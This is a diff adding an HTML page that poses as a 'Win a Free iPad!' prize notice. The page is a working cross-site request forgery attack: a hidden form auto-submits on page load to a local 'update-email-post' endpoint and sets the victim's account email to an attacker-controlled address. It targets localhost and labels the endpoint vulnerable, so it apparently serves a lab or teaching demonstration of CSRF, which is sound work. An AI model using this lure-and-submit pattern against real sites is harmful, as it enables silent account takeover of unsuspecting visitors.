@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Win a Free iPad!</title>
+</head>
+<body>
+    <h1>Congratulations! You won!</h1>
+    <p>Loading your prize details...</p>
+
+    <!-- Invisible form pointing to the vulnerable POST endpoint -->
+    <form id="csrfForm" action="http://localhost:5000/update-email-post" method="POST" style="display:none;">
+        <input type="hidden" name="email" value="hacked_via_post@attacker.com" />
+    </form>
+
+    <script>
+        //Automatically submit the form as soon as the page loads
+        document.getElementById('csrfForm').submit();
+    </script>
+</body>
+</html>
